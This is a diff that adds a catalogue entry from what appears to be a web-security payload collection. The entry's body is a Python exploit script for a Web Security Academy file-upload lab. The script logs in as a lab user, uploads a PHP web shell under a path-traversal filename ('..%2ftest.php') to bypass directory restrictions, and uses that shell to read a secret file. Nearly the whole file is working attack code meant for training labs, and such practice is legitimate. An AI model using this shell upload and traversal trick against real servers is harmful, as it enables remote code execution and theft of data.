@@ -1,0 +1,19 @@
+id: wsa/file-upload-vulnerabilities/lab-03/file_upload_lab_03.py
+title: file_upload_lab_03.py
+category: Payloads
+tool: null
+vuln_class: File Upload Vulnerabilities
+tags:
+- wsa
+- file-upload-vulnerabilities
+- python
+source_repo: Web-Security-Academy-Series
+source_path: file-upload-vulnerabilities/lab-03/file_upload_lab_03.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/file-upload-vulnerabilities/lab-03/file_upload_lab_03.py
+source_license: GPL-3.0-or-later
+upstream_hash: 199d896599871ff933b412d1ef21c3b7df770ee2f9a199ec3c2068365a72ccb5
+ingest_hash: 6a32b161aa91e8307533a6da096018d8a36eacade7297ddd4a9445addf61bbe6
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# file_upload_lab_03.py\n\n```python\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport random, string\nfrom requests_toolbelt import MultipartEncoder\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef get_csrf_token(s, url):\n\n    r = s.get(url, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    csrf = soup.find(\"input\", {'name': 'csrf'})['value']\n    return csrf\n\ndef exploit_file_upload(s, url):\n\n    # Get CSRF token\n    login_url = url + '/login'\n    csrf_token = get_csrf_token(s, login_url)\n\n    # Login as wiener\n    print(\"(+) Logging in as the wiener user...\")\n    data_login = {'csrf': csrf_token, 'username': 'wiener', 'password': 'peter'}\n    r = s.post(login_url, data=data_login, verify=False, proxies=proxies)\n\n    if 'Log out' in r.text:\n        print(\"(+) Successfully logged in as the wiener user...\")\n\n        # Uploading avatar\n        print(\"(+) Uploading web shell...\")\n        my_account_url = url + '/my-account'\n        csrf_token = get_csrf_token(s, my_account_url)\n        avatar_url = url + '/my-account/avatar'\n        params = {'avatar': ('..%2ftest.php', \"<?php system($_GET['cmd']); ?>\", \"application/x-php\"),\n        'user': 'wiener',\n        'csrf': csrf_token}\n\n        boundary = '------WebKitFormBoundary' + ''.join(random.sample(string.ascii_letters + string.digits, 16))\n\n        m = MultipartEncoder(fields=params, boundary=boundary)\n\n        headers = {'Content-Type': m.content_type}\n\n        r = s.post(avatar_url, data=m, headers=headers, verify=False, proxies=proxies)\n\n        # Execute web shell\n        print(\"(+) The following is the content of the secret file: \")\n        cmd_url = url + '/files/test.php?cmd=cat /home/carlos/secret'\n        r = s.get(cmd_url, verify=False, proxies=proxies)\n        print(r.text)\n    else:\n        print(\"(-) Could not login as user.\")\n        sys.exit(-1)\n\n\ndef main():\n    if len(sys.argv) !=2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    exploit_file_upload(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
